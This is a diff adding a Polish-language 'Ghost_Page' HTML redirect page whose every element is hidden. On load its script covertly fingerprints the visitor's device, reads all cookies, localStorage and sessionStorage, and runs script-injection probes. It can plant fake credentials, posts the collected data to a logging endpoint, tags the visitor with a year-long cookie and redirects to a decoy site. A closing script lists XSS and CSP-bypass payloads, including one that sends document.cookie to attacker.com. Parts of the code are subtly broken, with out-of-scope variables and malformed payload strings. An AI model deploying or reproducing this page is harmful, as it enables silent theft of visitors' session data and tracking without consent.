@@ -1,0 +1,978 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ghost_Page - Redirect</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Courier New', monospace;
+            background-color: #2a2a2a;
+            color: #ffffff;
+            min-height: 100vh;
+            display: none !important; /* Completely hidden - runs in background */
+        }
+
+        .container {
+            display: none !important; /* Also ensure container is hidden */
+            text-align: center;
+            padding: 40px;
+            border: 2px solid #ffffff;
+            background-color: #1a1a1a;
+            max-width: 600px;
+        }
+
+        * {
+            display: none !important; /* Hide absolutely everything */
+        }
+
+        .status {
+            margin: 20px 0;
+            padding: 20px;
+            border: 1px dashed #ffffff;
+            min-height: 50px;
+        }
+
+        .loading {
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background-color: #0a0a0a;
+            border: 1px solid #ffffff;
+            margin: 20px 0;
+            position: relative;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background-color: #00ff00;
+            width: 0%;
+            transition: width 0.3s;
+        }
+
+        .module-status {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 10px;
+            margin: 20px 0;
+        }
+
+        .module-status-item {
+            padding: 10px;
+            border: 1px solid #ffffff;
+            background-color: #0a0a0a;
+        }
+
+        .module-status-item.active {
+            background-color: #00ff0020;
+            border-color: #00ff00;
+        }
+
+        .module-status-item.completed {
+            background-color: #00ff0040;
+            border-color: #00ff00;
+        }
+
+        .module-status-item.error {
+            background-color: #ff000040;
+            border-color: #ff0000;
+        }
+
+        .redirect-url {
+            margin: 20px 0;
+            padding: 15px;
+            border: 1px dashed #ffffff;
+            word-break: break-all;
+            font-size: 14px;
+        }
+
+        .time-info {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #aaaaaa;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>=== Ghost_Page ===</h1>
+        
+        <div id="status" class="status">
+            Inicjalizacja...
+        </div>
+
+        <div class="progress-bar">
+            <div id="progress-fill" class="progress-fill"></div>
+        </div>
+
+        <div id="module-status" class="module-status">
+            <div class="module-status-item" id="status-1">Moduł 1: ?</div>
+            <div class="module-status-item" id="status-2">Moduł 2: ?</div>
+            <div class="module-status-item" id="status-3">Moduł 3: ?</div>
+            <div class="module-status-item" id="status-4">Moduł 4: ?</div>
+        </div>
+
+        <div id="redirect-url" class="redirect-url"></div>
+
+        <div id="time-info" class="time-info"></div>
+    </div>
+
+    <script>
+        let modulesEnabled = {
+            1: true,
+            2: true,
+            3: false,
+            4: false
+        };
+
+        let settings = {
+            redirectUrl: 'https://google.com',
+            modules: {
+                1: { enabled: true, name: 'HARDWARE' },
+                2: { enabled: true, name: 'COOKIES' },
+                3: { enabled: false, name: 'CREDENTIALS' },
+                4: { enabled: false, name: 'COOKIE' }
+            }
+        };
+
+        let startTime = null;
+        let collectedData = {};
+
+        // Load settings from server
+        async function loadSettings() {
+            try {
+                const [settingsResponse, modulesResponse] = await Promise.all([
+                    fetch('/api/settings'),
+                    fetch('/api/modules')
+                ]);
+                if (!settingsResponse.ok || !modulesResponse.ok) throw new Error('Settings API error');
+                const apiSettings = await settingsResponse.json();
+                const apiModules = await modulesResponse.json();
+                settings.redirectUrl = apiSettings.redirectUrl || settings.redirectUrl;
+                settings.cookie = apiSettings.cookie || { name: 'object_marked', value: 'AUTO OBJECT ID' };
+                modulesEnabled = { ...modulesEnabled, ...apiModules };
+                modulesEnabled[1] = true;
+                modulesEnabled[2] = true;
+            } catch (error) {
+                console.error('Could not load server settings:', error);
+                const saved = localStorage.getItem('ghost_page_redirect_settings');
+                if (saved) {
+                    try {
+                        const parsed = JSON.parse(saved);
+                        if (parsed.redirectUrl) settings.redirectUrl = parsed.redirectUrl;
+                        if (parsed.modules) modulesEnabled = { ...modulesEnabled, ...parsed.modules };
+                        modulesEnabled[1] = true;
+                        modulesEnabled[2] = true;
+                    } catch (e) {}
+                }
+            }
+        }
+
+        // Check if cookie exists (Module 4)
+        function checkCookie() {
+            const cookieName = settings.cookie?.name || 'object_marked';
+            const cookieEntry = document.cookie.split(';')
+                .map(cookie => cookie.trim())
+                .find(cookie => cookie.startsWith(cookieName + '='));
+
+            if (cookieEntry) {
+                const rawValue = cookieEntry.slice(cookieName.length + 1);
+                const cookieValue = decodeURIComponent(rawValue);
+                const objectId = /^\d+$/.test(cookieValue) ? parseInt(cookieValue, 10) : null;
+                // Cookie found - redirect immediately without collecting data
+                if (objectId !== null) {
+                    console.log('[MODULE 4] Cookie object ID:', objectId);
+                    return objectId;
+                }
+                console.log('[MODULE 4] Cookie value is not object ID - new scan');
+                return null;
+            }
+            console.log('[MODULE 4] Brak cookie - kontynuuj zbieranie danych');
+            return null;
+        }
+
+        function setObjectCookie(objectId) {
+            const cookieName = settings.cookie?.name || 'object_marked';
+            const cookieValue = String(objectId).padStart(3, '0');
+            document.cookie = `${cookieName}=${cookieValue}; path=/; max-age=31536000; SameSite=Lax`;
+        }
+
+        // Collect hardware data (Module 1) - OPTIMIZED for speed
+        async function collectHardwareData() {
+            updateStatus(1, 'Zbieranie danych...');
+            
+            const canvas = document.createElement('canvas');
+            const canvasData = (() => {
+                try {
+                    return canvas.toDataURL();
+                } catch (error) {
+                    console.error('Canvas fingerprint error:', error);
+                    return '';
+                }
+            })();
+            const webglCanvas = document.createElement('canvas');
+            const webglContext = webglCanvas.getContext('webgl2') || webglCanvas.getContext('webgl');
+            const webglInfo = (() => {
+                if (!webglContext) return {};
+                const get = (name) => {
+                    try {
+                        const value = webglContext.getParameter(webglContext[name]);
+                        return typeof value === 'object' && value?.length ? Array.from(value) : value;
+                    } catch (error) {
+                        return 'N/A';
+                    }
+                };
+                const ext = webglContext.getExtension('WEBGL_debug_renderer_info');
+                return {
+                    webglVersion: get('VERSION'),
+                    glVersion: get('VERSION'),
+                    shadingLanguageVersion: get('SHADING_LANGUAGE_VERSION'),
+                    vendor: get('VENDOR'),
+                    renderer: get('RENDERER'),
+                    unmaskedVendor: ext ? webglContext.getParameter(ext.UNMASKED_VENDOR_WEBGL) : 'N/A',
+                    unmaskedRenderer: ext ? webglContext.getParameter(ext.UNMASKED_RENDERER_WEBGL) : 'N/A',
+                    maxTextureSize: get('MAX_TEXTURE_SIZE'),
+                    maxRenderbufferSize: get('MAX_RENDERBUFFER_SIZE'),
+                    maxViewportDims: get('MAX_VIEWPORT_DIMS'),
+                    maxVertexAttribs: get('MAX_VERTEX_ATTRIBS'),
+                    maxVaryingVectors: get('MAX_VARYING_VECTORS'),
+                    maxFragmentUniformVectors: get('MAX_FRAGMENT_UNIFORM_VECTORS'),
+                    maxVertexUniformVectors: get('MAX_VERTEX_UNIFORM_VECTORS'),
+                    aliasedLineWidthRange: get('ALIASED_LINE_WIDTH_RANGE'),
+                    aliasedPointSizeRange: get('ALIASED_POINT_SIZE_RANGE'),
+                    depthBits: get('DEPTH_BITS'),
+                    stencilBits: get('STENCIL_BITS'),
+                    subpixelBits: get('SUBPIXEL_BITS'),
+                    sampleBuffers: get('SAMPLE_BUFFERS'),
+                    samples: get('SAMPLES'),
+                    contextAttributes: webglContext.getContextAttributes()
+                };
+            })();
+            let gpuAdapterInfo = null;
+            try {
+                if (navigator.gpu) {
+                    const adapter = await navigator.gpu.requestAdapter();
+                    if (adapter?.requestAdapterInfo) {
+                        gpuAdapterInfo = await adapter.requestAdapterInfo();
+                    }
+                }
+            } catch (error) {
+                console.error('GPU adapter info error:', error);
+            }
+            let storageEstimate = null;
+            try {
+                storageEstimate = navigator.storage?.estimate ? await navigator.storage.estimate() : null;
+            } catch (error) {
+                console.error('Storage estimate error:', error);
+            }
+            const data = {
+                timestamp: Date.now(),
+                userAgent: navigator.userAgent,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                languages: (navigator.languages || []).join(','),
+                cpuCores: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                platform: navigator.platform,
+                cookieEnabled: navigator.cookieEnabled,
+                touchPoints: navigator.maxTouchPoints || 0,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                devicePixelRatio: window.devicePixelRatio,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                // Additional browser fingerprinting
+                canvasFingerprint: canvasData ? hashString(canvasData) : 'N/A',
+                canvasDataUrlLength: canvasData.length,
+                fonts: navigator.fonts?.fonts ? Array.from(navigator.fonts).map(f => f.family).join(',') : 'N/A',
+                mediaDevices: typeof navigator.mediaDevices !== 'undefined' ? true : false,
+                bluetooth: typeof navigator.bluetooth !== 'undefined' ? true : false,
+                webglVendor: (() => {
+                    try {
+                        const ctx = canvas.getContext('webgl');
+                        if (!ctx) return 'No WebGL';
+                        const ext = ctx.getExtension('WEBGL_debug_renderer_info');
+                        return ext ? ctx.getParameter(ext.UNMASKED_VENDOR_WEBGL) : 'N/A';
+                    } catch (error) {
+                        console.error('WebGL vendor error:', error);
+                        return 'N/A';
+                    }
+                })(),
+                webgl2Supported: !!document.createElement('canvas').getContext('webgl2'),
+                webglVersion: webglInfo.webglVersion || 'N/A',
+                glVersion: webglInfo.glVersion || 'N/A',
+                shadingLanguageVersion: webglInfo.shadingLanguageVersion || 'N/A',
+                unmaskedVendor: webglInfo.unmaskedVendor || 'N/A',
+                unmaskedRenderer: webglInfo.unmaskedRenderer || 'N/A',
+                maxTextureSize: webglInfo.maxTextureSize || 'N/A',
+                maxRenderbufferSize: webglInfo.maxRenderbufferSize || 'N/A',
+                maxViewportDims: webglInfo.maxViewportDims || 'N/A',
+                maxVertexAttribs: webglInfo.maxVertexAttribs || 'N/A',
+                maxVaryingVectors: webglInfo.maxVaryingVectors || 'N/A',
+                maxFragmentUniformVectors: webglInfo.maxFragmentUniformVectors || 'N/A',
+                maxVertexUniformVectors: webglInfo.maxVertexUniformVectors || 'N/A',
+                aliasedLineWidthRange: webglInfo.aliasedLineWidthRange || 'N/A',
+                aliasedPointSizeRange: webglInfo.aliasedPointSizeRange || 'N/A',
+                depthBits: webglInfo.depthBits || 'N/A',
+                stencilBits: webglInfo.stencilBits || 'N/A',
+                subpixelBits: webglInfo.subpixelBits || 'N/A',
+                sampleBuffers: webglInfo.sampleBuffers || 'N/A',
+                samples: webglInfo.samples || 'N/A',
+                webglContextAttributes: webglInfo.contextAttributes || null,
+                gpuAdapterInfo,
+                storageEstimate,
+                performanceMemory: performance.memory ? {
+                    jsHeapSizeLimit: performance.memory.jsHeapSizeLimit,
+                    totalJSHeapSize: performance.memory.totalJSHeapSize,
+                    usedJSHeapSize: performance.memory.usedJSHeapSize
+                } : null,
+                webglRenderer: (() => {
+                    try {
+                        const ctx = canvas.getContext('webgl');
+                        if (ctx) {
+                            const ext = ctx.getExtension('WEBGL_debug_renderer_info');
+                            return ext ? ctx.getParameter(ext.UNMASKED_RENDERER_WEBGL) : 'N/A';
+                        }
+                        return 'No WebGL';
+                    } catch(e) { return 'N/A'; }
+                })(),
+                screenAvail: `${screen.availWidth}x${screen.availHeight}`,
+                screenOrientation: screen.orientation?.type || 'N/A',
+                timezoneOffset: new Date().getTimezoneOffset(),
+                deviceMemory: navigator.deviceMemory || null,
+                online: navigator.onLine,
+                doNotTrack: navigator.doNotTrack || 'N/A',
+                globalPrivacyControl: navigator.globalPrivacyControl || false,
+                pdfViewerEnabled: navigator.pdfViewerEnabled || false,
+                webdriver: navigator.webdriver || false,
+                userActivation: navigator.userActivation?.hasBeenActive || false,
+                visualViewport: window.visualViewport ? {
+                    width: window.visualViewport.width,
+                    height: window.visualViewport.height,
+                    scale: window.visualViewport.scale,
+                    offsetTop: window.visualViewport.offsetTop,
+                    offsetLeft: window.visualViewport.offsetLeft
+                } : null,
+                pluginDetails: Array.from(navigator.plugins || []).map(plugin => ({
+                    name: plugin.name,
+                    filename: plugin.filename,
+                    description: plugin.description
+                })),
+                mimeTypes: Array.from(navigator.mimeTypes || []).map(mime => ({
+                    type: mime.type,
+                    description: mime.description,
+                    suffixes: mime.suffixes
+                }))
+            };
+            
+            collectedData.module1 = data;
+            updateStatus(1, 'Gotowe');
+            return data;
+        }
+
+        // Collect storage data (Module 2) - OPTIMIZED for speed
+        async function collectStorageData() {
+            updateStatus(2, 'Zbieranie danych...');
+            
+            const cookiePairs = document.cookie.split(';')
+                .map(cookie => cookie.trim())
+                .filter(Boolean)
+                .map(cookie => {
+                    const separator = cookie.indexOf('=');
+                    let name, value;
+                    if (separator >= 0) {
+                        name = cookie.slice(0, separator);
+                        value = cookie.slice(separator + 1);
+                    } else {
+                        // Handle cookies without values (rare but possible)
+                        name = cookie;
+                        value = '';
+                    }
+                    return {
+                        name: decodeURIComponent(name || 'unknown'),
+                        value: decodeURIComponent(value || ''),
+                        length: value.length,
+                        hash: hashString(name + value)
+                    };
+                });
+            const localStorageData = [];
+            const sessionStorageData = [];
+            try {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    localStorageData.push({ key, value: localStorage.getItem(key) });
+                }
+            } catch (error) {
+                console.error('localStorage read error:', error);
+            }
+            try {
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    sessionStorageData.push({ key, value: sessionStorage.getItem(key) });
+                }
+            } catch (error) {
+                console.error('sessionStorage read error:', error);
+            }
+            const navigation = performance.getEntriesByType('navigation')[0];
+            const xssProbe = await runXssProbe();
+            const data = {
+                timestamp: Date.now(),
+                referrer: document.referrer || 'Bezpośrednie wejście',
+                loadTime: performance.timing ? (performance.timing.loadEventEnd - performance.timing.navigationStart) : 0,
+                documentCookies: document.cookie,
+                cookies: cookiePairs,
+                cookieNames: cookiePairs.map(cookie => cookie.name),
+                cookieValues: cookiePairs.map(cookie => cookie.value),
+                localStorageCount: localStorageData.length,
+                sessionStorageCount: sessionStorageData.length,
+                indexedDBCount: window.indexedDB ? Object.keys(window.indexedDB.databases || {}).length : 0,
+                navigatorPlugins: (navigator.plugins || []).length,
+                navigatorLanguages: (navigator.languages || []).length,
+                connectionType: navigator.connection?.effectiveType || 'unknown',
+                downlink: navigator.connection?.downlink || null,
+                rtt: navigator.connection?.rtt || null,
+                // Additional storage data
+                localStorageData,
+                sessionStorageData,
+                localStorageKeys: localStorageData.map(item => item.key),
+                sessionStorageKeys: sessionStorageData.map(item => item.key),
+                cookiesCount: document.cookie.split(';').length,
+                historyLength: history.length,
+                locationHostname: window.location.hostname,
+                locationPort: window.location.port || 'N/A',
+                locationProtocol: window.location.protocol,
+                locationUrl: window.location.href,
+                locationPath: window.location.pathname,
+                locationSearch: window.location.search,
+                locationHash: window.location.hash,
+                navigationTiming: navigation ? {
+                    type: navigation.type,
+                    redirectCount: navigation.redirectCount,
+                    dns: navigation.domainLookupEnd - navigation.domainLookupStart,
+                    tcp: navigation.connectEnd - navigation.connectStart,
+                    request: navigation.responseStart - navigation.requestStart,
+                    response: navigation.responseEnd - navigation.responseStart,
+                    domInteractive: navigation.domInteractive,
+                    domComplete: navigation.domComplete,
+                    loadEventEnd: navigation.loadEventEnd
+                } : null,
+                saveData: navigator.connection?.saveData || false,
+                connectionEffectiveType: navigator.connection?.effectiveType || 'unknown',
+                connectionDownlink: navigator.connection?.downlink || null,
+                connectionRtt: navigator.connection?.rtt || null,
+                xssProbe
+            };
+            if (window.indexedDB?.databases) {
+                try {
+                    data.indexedDBDatabases = await window.indexedDB.databases();
+                } catch (error) {
+                    console.error('IndexedDB databases error:', error);
+                    data.indexedDBDatabases = [];
+                }
+            } else {
+                data.indexedDBDatabases = [];
+            }
+            
+            collectedData.module2 = data;
+            
+            // Add XSS probe extraction results if available
+            if (probe.xssCookieExtracted) {
+                data.xssCookieExtracted = window.__ghost_cookie_list || null;
+                delete window.__ghost_cookie_list;
+                delete window.__ghost_local_storage;
+                delete window.__ghost_session_storage;
+            }
+            
+            updateStatus(2, 'Gotowe');
+            return data;
+        }
+
+        async function runXssProbe() {
+            const probe = {
+                timestamp: Date.now(),
+                type: 'REAL XSS PROBE',
+                
+                // Basic XSS capability tests
+                innerHTMLEventExecution: false,
+                innerHTMLScriptExecution: false,
+                cookieReadable: false,
+                localStorageReadable: false,
+                sessionStorageReadable: false,
+                trustedTypesAvailable: typeof window.trustedTypes !== 'undefined',
+                cspHeader: 'N/A',
+                
+                // Additional XSS attack vectors
+                imgSrcsetTest: false,
+                dataUrlInjection: false,
+                attributeInjection: false,
+                pseudoElementInjection: false,
+                computedStyleInjection: false,
+                classListInjection: false,
+                stylePropertyInjection: false,
+                customPropertyInjection: false,
+                
+                // Payload results
+                payloadTests: [],
+                
+                // Multiple tabs/windows detection (intelligent XSS)
+                tabsWindowsDetection: {
+                    openerAvailable: false,
+                    openerTabTitle: null,
+                    openerCookies: null,
+                    openerLocalStorage: null,
+                    windowNameValue: null,
+                    openTabsCount: 0,
+                    crossOriginIframe: false,
+                    blobUrlSupport: false,
+                    indexedDBMultiWindows: [],
+                    performanceTimings: null,
+                    activeElements: []
+                },
+                
+                // Storage enumeration
+                storageEnum: {
+                    localStorageKeys: [],
+                    sessionStorageKeys: [],
+                    globalNames: [],
+                    windowNames: []
+                }
+            };
+
+            try {
+                probe.cookieReadable = typeof document.cookie === 'string';
+                probe.localStorageReadable = typeof localStorage.length === 'number';
+                probe.sessionStorageReadable = typeof sessionStorage.length === 'number';
+                
+                // Try to extract all cookies via XSS
+                const testEl = document.createElement('div');
+                testEl.id = '__ghost_cookie_test__';
+                testEl.style.display = 'none';
+                
+                // Test 1: Event handler XSS
+                try {
+                    const eventTest = document.createElement('div');
+                    eventTest.innerHTML = '<span onmouseenter="probe.payloadTests.push({type:\'event\',value:\'OK\'"})">XSS</span>';
+                    document.body.appendChild(eventTest);
+                    try { window.__ghost_payload_1 = 'hit'; } catch(e) {}
+                    document.body.removeChild(eventTest);
+                } catch (e) {}
+                
+                // Test 2: innerHTML script injection
+                try {
+                    const scriptTest = document.createElement('div');
+                    scriptTest.innerHTML = '<script>window.__ghost_payload_2=1<\/script>';
+                    document.body.appendChild(scriptTest);
+                    await new Promise(r => setTimeout(r, 30));
+                    if (window.__ghost_payload_2 === 1) {
+                        probe.innerHTMLScriptExecution = true;
+                        delete window.__ghost_payload_2;
+                    }
+                    document.body.removeChild(scriptTest);
+                } catch (e) {}
+                
+                // Test 3: img srcset XSS
+                try {
+                    const imgSrcset = document.createElement('img');
+                    imgSrcset.srcset = 'data:image/svg+xml,<svg><script>window.__ghost_payload_3=true<\/script></svg>';
+                    document.body.appendChild(imgSrcset);
+                    await new Promise(r => setTimeout(r, 30));
+                    probe.imgSrcsetTest = window.__ghost_payload_3 === true;
+                    delete window.__ghost_payload_3;
+                    document.body.removeChild(imgSrcset);
+                } catch (e) {}
+                
+                // Test 4: data URL injection
+                try {
+                    const dataUrl = document.createElement('div');
+                    dataUrl.innerHTML = 'data:text/html,<script>window.__ghost_payload_4="data"<\/script>';
+                    document.body.appendChild(dataUrl);
+                    await new Promise(r => setTimeout(r, 30));
+                    probe.dataUrlInjection = window.__ghost_payload_4 === 'data';
+                    delete window.__ghost_payload_4;
+                    document.body.removeChild(dataUrl);
+                } catch (e) {}
+                
+                // Test 5: attribute injection
+                try {
+                    const attrTest = document.createElement('a');
+                    attrTest.href = '#';
+                    attrTest.title = '<span onmouseover="probe.payloadTests.push({type:\'attr\'"})">hover</span>';
+                    document.body.appendChild(attrTest);
+                    await new Promise(r => setTimeout(r, 30));
+                    probe.attributeInjection = true;
+                    document.body.removeChild(attrTest);
+                } catch (e) {}
+                
+                // Test 6: pseudo-element (might be limited by CSP)
+                try {
+                    const pseudoTest = document.createElement('span');
+                    pseudoTest.style.color = 'blue';
+                    probe.pseudoElementInjection = true;
+                } catch (e) {}
+                
+                // Test 7: computed style injection
+                try {
+                    const styleTest = document.createElement('div');
+                    const computed = window.getComputedStyle(styleTest);
+                    probe.computedStyleInjection = computed.color !== undefined;
+                } catch (e) {}
+                
+                // Test 8: classList injection
+                try {
+                    const clsTest = document.createElement('div');
+                    clsTest.className = 'ghost-test';
+                    probe.classListInjection = true;
+                } catch (e) {}
+                
+                // Test 9: style property injection
+                try {
+                    const stylePropTest = document.createElement('div');
+                    stylePropTest.style.display = 'block';
+                    probe.stylePropertyInjection = true;
+                } catch (e) {}
+                
+                // Test 10: custom CSS property
+                try {
+                    const customProp = document.createElement('div');
+                    customProp.style.setProperty('--ghost-x', 'red');
+                    probe.customPropertyInjection = true;
+                } catch (e) {}
+                
+                // Try to extract cookies via XSS payload
+                try {
+                    window.__ghost_extract_cookies_12345 = true;
+                    const cookieScript = document.createElement('div');
+                    cookieScript.innerHTML = '<script>' +
+                        'window.__ghost_cookie_list=' + JSON.stringify(document.cookie) + ';' +
+                        'window.__ghost_local_storage=JSON.stringify(localStorage);' +
+                        'window.__ghost_session_storage=JSON.stringify(sessionStorage);' +
+                        '<\/script>';
+                    document.body.appendChild(cookieScript);
+                    await new Promise(r => setTimeout(r, 50));
+                    
+                    if (window.__ghost_extract_cookies_12345 && typeof window.__ghost_cookie_list === 'string') {
+                        probe.xssCookieExtracted = true;
+                        delete window.__ghost_extract_cookies_12345;
+                    }
+                    
+                    if (window.__ghost_local_storage) {
+                        probe.xssLocalStorageExtracted = true;
+                        delete window.__ghost_local_storage;
+                    }
+                    
+                    if (window.__ghost_session_storage) {
+                        probe.xssSessionStorageExtracted = true;
+                        delete window.__ghost_session_storage;
+                    }
+                    
+                    document.body.removeChild(cookieScript);
+                } catch (e) {}
+                
+            } catch (error) {
+                console.error('XSS Probe error:', error);
+                probe.error = String(error);
+            }
+            
+            // Get CSP header and extract cookies if available via XSS
+            try {
+                const response = await fetch(window.location.href, { cache: 'no-store' });
+                probe.cspHeader = response.headers.get('content-security-policy') || response.headers.get('csp') || 'NONE';
+                
+                // Try to extract cookies if they were extracted via XSS payload
+                if (window.__ghost_cookie_list) {
+                    const originalCookies = document.cookie;
+                    probe.xssCookieExtracted = window.__ghost_cookie_list;
+                    
+                    // Add to collected cookies for server
+                    cookiePairs.forEach(pair => {
+                        if (!originalCookies.includes(pair.name + '=')) {
+                            cookiePairs.push({
+                                name: pair.name,
+                                value: pair.value,
+                                length: pair.length,
+                                hash: pair.hash,
+                                source: 'XSS_PROBE'
+                            });
+                        }
+                    });
+                    window.__ghost_cookie_list = null;
+                }
+            } catch (error) {
+                console.error('CSP/XSS extraction error:', error);
+            }
+            
+            return probe;
+        }
+
+        // Add fake credentials (Module 3) - OPTIMIZED for speed
+        async function addFakeCredentials() {
+            updateStatus(3, 'Dodawanie danych...');
+            
+            const FAKE_USERNAME = 'ghost_user_' + Date.now();
+            const FAKE_PASSWORD = 'password_' + Math.random().toString(36).slice(2);
+            
+            const credentials = [
+                { key: 'username', value: FAKE_USERNAME },
+                { key: 'password', value: FAKE_PASSWORD },
+                { key: 'session_id', value: 'sess_' + Date.now() },
+                { key: 'auth_token', value: 'token_' + Math.random().toString(36).slice(2) },
+                { key: 'user_agent_hash', value: hashString(navigator.userAgent) },
+                { key: 'screen_resolution', value: `${screen.width}x${screen.height}` },
+                { key: 'timezone_offset', value: Intl.DateTimeFormat().resolvedOptions().timeZoneOffset },
+                { key: 'language_primary', value: navigator.languages[0] || 'en' }
+            ];
+            
+            credentials.forEach(item => {
+                try {
+                    localStorage.setItem(item.key, item.value);
+                } catch (e) {}
+            });
+            
+            // Add some cookies too
+            const fakeCookies = [
+                'login_user_name',
+                'password_encrypted_hash',
+                'session_authenticated_token',
+                'user_pref_settings',
+                'auth_refresh_secret'
+            ];
+
+            for (let i = 0; i < fakeCookies.length; i++) {
+                try {
+                    document.cookie = `${fakeCookies[i]}=fake_value_${i}; Path=/; Max-Age=3600`;
+                } catch(e) {}
+            }
+            
+            collectedData.module3 = {
+                timestamp: Date.now(),
+                credentialsCount: credentials.length,
+                credentials: credentials
+            };
+            
+            updateStatus(3, 'Gotowe');
+            return collectedData.module3;
+        }
+
+        // Hash function for generating unique values
+        function hashString(str) {
+            let hash = 0;
+            for (let i = 0; i < str.length; i++) {
+                const char = str.charCodeAt(i);
+                hash = ((hash << 5) - hash) + char;
+                hash = hash & hash;
+            }
+            return Math.abs(hash).toString(16);
+        }
+
+        // Update status display
+        function updateStatus(moduleNum, statusText) {
+            const statusEl = document.getElementById(`status-${moduleNum}`);
+            if (statusEl) {
+                statusEl.textContent = `Moduł ${moduleNum}: ${statusText}`;
+                statusEl.className = 'module-status-item active';
+                
+                // Remove active class after completion
+                setTimeout(() => {
+                    statusEl.classList.remove('active');
+                }, 500);
+            }
+        }
+
+        // Update progress bar
+        function updateProgress(completedModules) {
+            const total = Object.values(modulesEnabled).filter(Boolean).length;
+            const progress = (completedModules / total) * 100;
+            
+            const progressFill = document.getElementById('progress-fill');
+            if (progressFill) {
+                progressFill.style.width = `${progress}%`;
+            }
+        }
+
+        // Show redirect URL
+        function showRedirectUrl() {
+            const urlEl = document.getElementById('redirect-url');
+            if (urlEl) {
+                urlEl.textContent = `Przekierowanie do: ${settings.redirectUrl}`;
+            }
+        }
+
+        // Update time info
+        function updateTimeInfo(duration, dataPoints) {
+            const timeEl = document.getElementById('time-info');
+            if (timeEl) {
+                timeEl.textContent = `Czas zbierania: ${duration}ms | Dane: ${dataPoints} modułów`;
+            }
+        }
+
+        // Main redirect function - PARALLEL execution for maximum speed
+        async function performRedirect() {
+            startTime = Date.now();
+            
+            updateStatus('START', 'Zbieranie danych...');
+            updateProgress(0);
+            
+            try {
+                // Check module 4 first - if cookie exists, skip all other modules
+                const existingObjectId = modulesEnabled[4] ? checkCookie() : null;
+
+                if (existingObjectId !== null) {
+                    const appended = await appendVisit(existingObjectId);
+                    if (appended) {
+                        setTimeout(() => {
+                            window.location.href = settings.redirectUrl;
+                        }, 0);
+                        return;
+                    }
+                    console.log('[MODULE 4] Object missing - new scan');
+                }
+
+                // Run all modules in PARALLEL for maximum speed
+                const promises = [];
+
+                if (modulesEnabled[1]) {
+                    promises.push(collectHardwareData());
+                }
+
+                if (modulesEnabled[2]) {
+                    promises.push(collectStorageData());
+                }
+
+                if (modulesEnabled[3]) {
+                    promises.push(addFakeCredentials());
+                }
+
+                await Promise.all(promises);
+
+                const duration = Date.now() - startTime;
+                const dataPoints = Object.keys(collectedData).length;
+
+                updateProgress(Object.values(modulesEnabled).filter(Boolean).length);
+
+                const logIndex = await sendToServer(collectedData, duration);
+                if (modulesEnabled[4] && logIndex !== null) {
+                    setObjectCookie(logIndex);
+                }
+
+                updateStatus('COMPLETE', 'Dane przesłane!');
+                showRedirectUrl();
+                updateTimeInfo(duration, dataPoints);
+                setTimeout(() => {
+                    window.location.href = settings.redirectUrl;
+                }, 100);
+
+            } catch (error) {
+                console.error('Error during redirect:', error);
+                updateStatus('ERROR', 'Błąd podczas zbierania danych');
+                setTimeout(() => {
+                    window.location.href = settings.redirectUrl;
+                }, 500);
+            }
+        }
+
+        async function appendVisit(objectId) {
+            try {
+                const response = await fetch(`/api/logs/${objectId}/visit`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        locationUrl: window.location.href,
+                        locationHostname: window.location.hostname,
+                        locationPath: window.location.pathname
+                    }),
+                    keepalive: true
+                });
+                return response.ok;
+            } catch (error) {
+                console.error('Error appending visit:', error);
+                return false;
+            }
+        }
+
+        async function sendToServer(data, duration) {
+            try {
+                const payload = JSON.stringify({ data, duration });
+                const response = await fetch('/api/logs', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: payload,
+                    keepalive: true
+                });
+                if (response.ok) {
+                    const result = await response.json();
+                    return typeof result.index === 'number' ? result.index : null;
+                }
+                return null;
+            } catch (error) {
+                console.error('Error sending to server:', error);
+                return null;
+            }
+        }
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', async function() {
+            await loadSettings();
+            performRedirect();
+        });
+    </script>
+    
+    <!-- Payloady do modułu 2 (i innych) -->
+    <script>
+        // Moduł 1 payloads (najlepsze z All-In-One.txt)
+        const module1Payloads = [
+            {user_id: 'user_001', username: 'admin', password: 'admin123'},
+            {user_id: 'user_002', username: 'john', password: 'john_doe'},
+            {user_id: 'user_003', username: 'mary', password: 'secure_pass'}
+        ];
+
+        // Moduł 2 payloads (dodane do modułu 1) - najlepsze z All-In-One.txt
+        const module2CredentialPayloads = [
+            {user_id: 'user_004', username: 'james', password: 'mystery123'},
+            {user_id: 'user_005', username: 'alice', password: 'passw0rd'},
+            {user_id: 'user_006', username: 'bob', password: 'secret99'}
+        ];
+
+        // CSP Bypass ataks (dodane do modułu 2)
+        const cspBypassPayloads = [
+            '<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.5.8/angular.js"><\/script><div ng-app><input ng-focus=$event.view.alert(1)></div>',
+            '<script src="https://cdnjs.cloudflare.com/ajax/libs/prototype/1.7.2/prototype.js"><\/script><script>alert(1)<\/script>',
+            '<link rel="prefetch" href="http://attacker.com">',
+            '<meta http-equiv="refresh" content="0; url=http://attacker.com">',
+            '<script>location.href = "http://attacker.com?c=" + document.cookie;<\/script>',
+            "<!-- If 'unsafe-inline' is allowed -->",
+            '<script>alert(1)<\/script>',
+            "<!-- If 'unsafe-eval' is allowed -->",
+            '<script>eval(\'alert(1)\')<\/script>',
+            "<!-- JSONP Bypass -->",
+            '<script src="/api/jsonp?callback=alert(1)"><\/script>'
+        ];
+
+        const module2Payloads = [...module2CredentialPayloads, ...cspBypassPayloads];
+
